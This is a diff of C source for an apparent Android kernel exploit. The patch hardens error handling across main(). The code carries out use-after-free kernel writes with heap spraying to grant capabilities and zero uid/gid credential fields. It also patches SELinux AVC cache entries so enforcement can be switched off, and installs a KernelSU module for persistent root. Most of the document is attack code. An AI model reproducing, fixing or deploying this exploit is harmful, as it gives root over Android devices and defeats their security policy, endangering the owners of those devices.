+            if (direct_uaf_write(R + 0x32, spray_n, spread_ms) < 0) {
+                fprintf(stderr, "[-] caps: UAF write failed\n");
+                break;
+            }
             spray_drain();
         }
         if ((caps[0] & 0x000000000000000eULL) != 0x000000000000000eULL ||
             need_prm) {
-            (void)direct_uaf_write(R + 0x36, spray_n, spread_ms);
+            if (direct_uaf_write(R + 0x36, spray_n, spread_ms) < 0) {
+                fprintf(stderr, "[-] caps: UAF write failed\n");
+                break;
+            }
             spray_drain();
         }
         if ((caps[0] & 0x0000000e00050000ULL) != 0x0000000e00050000ULL) {
-            (void)direct_uaf_write(R + 0x3a, spray_n, spread_ms);
+            if (direct_uaf_write(R + 0x3a, spray_n, spread_ms) < 0) {
+                fprintf(stderr, "[-] caps: UAF write failed\n");
+                break;
+            }
             spray_drain();
             fired_w2 = 1;
         }
         if ((caps[0] & 0x0005000000000000ULL) != 0x0005000000000000ULL ||
             (caps[1] & 0xffffULL) != 0x0eULL || fired_w2) {
-            (void)direct_uaf_write(R + 0x3e, spray_n, spread_ms);
+            if (direct_uaf_write(R + 0x3e, spray_n, spread_ms) < 0) {
+                fprintf(stderr, "[-] caps: UAF write failed\n");
+                break;
+            }
             spray_drain();
         }
         /* The real uid/gid must match euid/egid, or exec treats the
@@ -2251,11 +2537,17 @@ int main(int argc, char **argv) {
          * The +0x4 zero store also clears gid; +0x18 clears egid (and
          * fsuid, already 0). */
         if (caps[3] != 0) {
-            (void)direct_uaf_write_syn(R + 0x4, spray_n, spread_ms);
+            if (direct_uaf_write_syn(R + 0x4, spray_n, spread_ms) < 0) {
+                fprintf(stderr, "[-] caps: UAF write failed\n");
+                break;
+            }
             spray_drain();
         }
         if (caps[5] != 0) {
-            (void)direct_uaf_write_syn(R + 0x18, spray_n, spread_ms);
+            if (direct_uaf_write_syn(R + 0x18, spray_n, spread_ms) < 0) {
+                fprintf(stderr, "[-] caps: UAF write failed\n");
+                break;
+            }
             spray_drain();
         }
         memset(caps, 0, sizeof(caps));
@@ -2288,15 +2580,40 @@ int main(int argc, char **argv) {
      *    is dead after the domain move, so it is a file. */
     {
         int kf = open("/data/local/tmp/ksu.cfg",
-                      O_CREAT | O_WRONLY | O_TRUNC, 0644);
+                      O_CREAT | O_WRONLY | O_TRUNC | O_NOFOLLOW | O_CLOEXEC,
+                      0644);
+        int cfg_bad = 0;
 
-        if (kf >= 0) {
-            char kb[320];
+        if (kf < 0) {
+            fprintf(stderr, "[-] ksu.cfg open failed errno=%d\n", errno);
+            cfg_bad = 1;
+        } else {
+            char kb[512];
             int kn = snprintf(kb, sizeof kb, "inline %#llx %s %s\n", slide,
                               syms, ksud_mode ? "late-load" : "finit_module");
 
-            (void)!write(kf, kb, (size_t)kn);
-            close(kf);
+            if (kn < 0 || (size_t)kn >= sizeof kb) {
+                fprintf(stderr, "[-] ksu.cfg entry too long (syms=%s)\n",
+                        syms);
+                cfg_bad = 1;
+            } else if (write(kf, kb, (size_t)kn) != kn) {
+                fprintf(stderr, "[-] ksu.cfg write failed errno=%d\n",
+                        errno);
+                cfg_bad = 1;
+            }
+            if (close(kf) != 0) {
+                fprintf(stderr, "[-] ksu.cfg close failed errno=%d\n",
+                        errno);
+                cfg_bad = 1;
+            }
+        }
+        if (cfg_bad) {
+            if (go >= 0) {
+                char q = 'Q';
+
+                (void)!write(go, &q, 1);
+            }
+            _exit(1);
         }
     }
 #else
@@ -2309,6 +2626,8 @@ int main(int argc, char **argv) {
      *    (node+28) makes avc_denied() return 0 for that cached decision,
      *    so the child's own setenforce store is allowed and no
      *    selinux_state memory is touched. */
+    int final_stage_ok = 0;
+
     int avc_ok = 0;
 
 #ifndef DITING_NO_KSU
@@ -2316,11 +2635,20 @@ int main(int argc, char **argv) {
     if (ksu_preprepare_module(slide, syms) != 0)
         printf("[-] module pre-patch failed\n");
 #endif
-    (void)direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms);
+    if (direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0) {
+        fprintf(stderr, "[-] avc: fsuid zero write failed\n");
+        if (go >= 0) {
+            char q = 'Q';
+            (void)!write(go, &q, 1);
+        }
+        _exit(1);
+    }
     spray_drain();
+    if (attempts < 1)
+        attempts = 4;
+    else if (attempts > 16)
+        attempts = 16;
     int avc_max_rounds = (int)attempts;
-    if (avc_max_rounds < 1) avc_max_rounds = 4;
-    else if (avc_max_rounds > 16) avc_max_rounds = 16;
     printf("[*] avc: max_rounds=%d (--attempts=%ld)\n", avc_max_rounds, attempts);
     for (int round = 0; round < avc_max_rounds && !avc_ok; round++) {
         struct {
@@ -2346,7 +2674,8 @@ int main(int argc, char **argv) {
             printf(" %#llx", (unsigned long long)rb.cand[k]);
         printf("\n");
         if (!rb.open_ok) {
-            (void)direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms);
+            if (direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0)
+                fprintf(stderr, "[-] avc: UAF write failed\n");
             spray_drain();
             continue;
         }
@@ -2384,8 +2713,11 @@ int main(int argc, char **argv) {
             if (cur_mode == 0) {
                 int ci = rep_n - 1;
 
-                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
-                                       spread_ms);
+                if (direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                                     spread_ms) < 0) {
+                    fprintf(stderr, "[-] avc: UAF write failed\n");
+                    break;
+                }
                 spray_drain();
                 sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
@@ -2395,11 +2727,18 @@ int main(int argc, char **argv) {
                     if (enf == 0) avc_ok = 1;
                 }
             } else if (cur_mode == 1) {
+                int wfail = 0;
                 for (int ci = 0; ci < rep_n; ci++) {
-                    (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
-                                           spread_ms);
+                    if (direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                                         spread_ms) < 0) {
+                        fprintf(stderr, "[-] avc: UAF write failed\n");
+                        wfail = 1;
+                        break;
+                    }
                     spray_drain();
                 }
+                if (wfail)
+                    break;
                 sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
@@ -2410,8 +2749,11 @@ int main(int argc, char **argv) {
             } else if (cur_mode == 2) {
                 for (int ci = rep_n - 1; ci >= 0 && !avc_ok; ci--) {
                     for (int t = 0; t < 2 && !avc_ok; t++) {
-                        (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
-                                               spread_ms);
+                        if (direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                                             spread_ms) < 0) {
+                            fprintf(stderr, "[-] avc: UAF write failed\n");
+                            break;
+                        }
                         spray_drain();
                         sleep_ms_exact(cur_delay);
                         if (write(go, "R", 1) != 1)
@@ -2424,8 +2766,11 @@ int main(int argc, char **argv) {
                     }
                 }
             } else {
-                (void)direct_uaf_write(rb.cand[0] + 28, spray_n,
-                                       spread_ms);
+                if (direct_uaf_write(rb.cand[0] + 28, spray_n,
+                                     spread_ms) < 0) {
+                    fprintf(stderr, "[-] avc: UAF write failed\n");
+                    break;
+                }
                 spray_drain();
                 sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
@@ -2461,11 +2806,16 @@ int main(int argc, char **argv) {
     (void)!write(go, "X", 1);
     {
         int gg = open("/data/local/tmp/go.flag",
-                      O_CREAT | O_WRONLY | O_TRUNC, 0644);
+                      O_CREAT | O_WRONLY | O_TRUNC | O_NOFOLLOW |
+                      O_CLOEXEC, 0644);
 
-        if (gg >= 0) {
-            (void)!write(gg, "1", 1);
-            close(gg);
+        if (gg < 0 || write(gg, "1", 1) != 1 || close(gg) != 0) {
+            fprintf(stderr, "[-] cannot create go.flag errno=%d\n",
+                    errno);
+            if (gg >= 0)
+                close(gg);
+            kill(child, SIGKILL);
+            return 1;
         }
     }
 
@@ -2473,6 +2823,7 @@ int main(int argc, char **argv) {
      *    build runs finit_module + ksud install inside the child before it
      *    opens cve99491.sh.out, so give it a larger window. */
     {
+        int saw_final = 0;
 #ifdef DITING_NO_KSU
         long dl = now_ms() + 30000;
 #else
@@ -2480,23 +2831,38 @@ int main(int argc, char **argv) {
 #endif
 
         while (now_ms() < dl) {
-            int sf = open("/data/local/tmp/cve99491.sh.out", O_RDONLY);
+            int sf = open("/data/local/tmp/cve99491.sh.out",
+                          O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
 
             if (sf >= 0) {
                 char sb[64];
                 ssize_t sn = read(sf, sb, sizeof(sb));
 
                 close(sf);
-                if (sn > 0)
+                if (sn > 0) {
+                    saw_final = 1;
                     break;
+                }
             }
             usleep(100000);
         }
+        if (saw_final) {
 #ifdef DITING_NO_KSU
-        printf("[*] child final stage finished (ksu disabled)\n");
+            printf("[*] child final stage finished (ksu disabled)\n");
 #else
-        printf("[*] child final stage finished (ksu enabled)\n");
+            printf("[*] child final stage finished (ksu enabled)\n");
 #endif
+        } else {
+            fprintf(stderr, "[-] child final stage did not start in time\n");
+        }
+        final_stage_ok = saw_final;
+        if (!saw_final) {
+            if (go >= 0) {
+                char q = 'Q';
+
+                (void)!write(go, &q, 1);
+            }
+        }
     }
     usleep(2000000);
     {
@@ -2525,7 +2891,7 @@ int main(int argc, char **argv) {
             }
             /* Keep proof files for the app to read after exit. */
         }
-        unlink("/data/local/tmp/go.flag");
+        unlink_warn("/data/local/tmp/go.flag");
     }
     {
         int status = 0;
@@ -2535,12 +2901,17 @@ int main(int argc, char **argv) {
 
             if (r == child) {
                 printf("[+] child shell exited status=%#x\n", status);
+                if (!(WIFEXITED(status) && WEXITSTATUS(status) == 0))
+                    final_stage_ok = 0;
                 break;
             }
             usleep(100000);
         }
     }
     spray_release();
-    printf("[+] done\n");
-    return 0;
+    if (final_stage_ok)
+        printf("[+] done\n");
+    else
+        printf("[-] done with failure\n");
+    return final_stage_ok ? 0 : 1;
 }
